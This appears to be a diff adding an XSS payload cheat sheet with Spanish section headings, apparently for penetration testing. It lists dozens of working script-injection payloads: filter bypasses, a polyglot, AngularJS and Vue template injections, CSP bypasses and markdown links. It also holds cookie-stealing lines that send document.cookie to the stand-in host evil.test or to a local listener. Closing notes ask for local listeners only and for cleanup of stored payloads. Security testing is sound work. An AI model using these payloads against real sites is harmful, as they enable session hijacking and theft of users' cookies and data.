@@ -1,0 +1,81 @@
+# Payloads XSS
+
+# === BÁSICO REFLEJADO ===
+<script>alert(1)</script>
+<script>alert('XSS')</script>
+<img src=x onerror=alert(1)>
+<svg onload=alert(1)>
+<svg/onload=alert(1)>
+<body onload=alert(1)>
+<iframe src=javascript:alert(1)>
+<a href=javascript:alert(1)>click</a>
+<details open ontoggle=alert(1)>
+
+# === EVENT HANDLERS ===
+<input autofocus onfocus=alert(1)>
+<select autofocus onfocus=alert(1)><option>x</option></select>
+<textarea autofocus onfocus=alert(1)>
+<keygen autofocus onfocus=alert(1)>
+<video><source onerror=alert(1)>
+<audio src=x onerror=alert(1)>
+
+# === JAVASCRIPT URI ===
+javascript:alert(1)
+javascript:/*--><svg/onload=alert(1)>
+JaVaScRiPt:alert(1)
+
+# === DATA URI ===
+data:text/html,<script>alert(1)</script>
+data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==
+
+# === BYPASS FILTROS ===
+<scr<script>ipt>alert(1)</scr</script>ipt>
+<SCRIPT>alert(1)</SCRIPT>
+<sCriPT>alert(1)</sCriPT>
+<script>alert(1)</script>
+<script>eval('al'+'ert(1)')</script>
+<script>setTimeout('alert(1)',0)</script>
+<script>Function('alert(1)')()</script>
+
+# === SIN <script> ===
+<img src=x onerror=alert(1)>
+<svg><script>alert(1)</script></svg>
+<math><mtext><option><FAKEFAKE><option></option><mglyph><svg><mtext><textarea><a title="</textarea><img src=x onerror=alert(1)>">
+
+# === POLYGLOT (universal) ===
+javascript:/*--></title></style></textarea></script></xmp><svg/onload='+/"/+/onmouseover=1/+/[*/[]/+alert(1)//'>
+
+# === DOM-BASED (test) ===
+<img src=x onerror=this.src='//evil.test/?c='+document.cookie>
+
+# === EXFIL DE COOKIES (PoC con listener LOCAL) ===
+<img src=x onerror="fetch('http://127.0.0.1:9999/x?c='+document.cookie)">
+<svg onload="fetch('http://127.0.0.1:9999/x?c='+btoa(document.cookie))">
+
+# === STORED CONTEXT (atributo) ===
+" onload=alert(1) "
+" autofocus onfocus=alert(1) x="
+"><script>alert(1)</script>
+'><script>alert(1)</script>
+
+# === FRAMEWORK SPECIFIC ===
+# AngularJS (versiones viejas):
+{{constructor.constructor('alert(1)')()}}
+# Vue:
+{{$root.constructor.constructor('alert(1)')()}}
+
+# === CSP BYPASS (algunos) ===
+<script src=//evil.test/x.js></script>           # bypass si CSP permite *
+<link rel=import href=//evil.test/x.html>       # antiguo
+<base href=//evil.test/>                        # cambia base
+
+# === HTML INJECTION / Markdown ===
+[click](javascript:alert(1))
+[click](data:text/html,<script>alert(1)</script>)
+![img](x onerror=alert(1))
+
+# Notas para confirmación:
+# - El payload debe EJECUTARSE en el navegador (no solo renderizarse como texto)
+# - Confirmar con listener local que recibe la cookie/data
+# - NUNCA usar exfil a dominio externo en pruebas (data leakage)
+# - Limpiar payloads almacenados al terminar
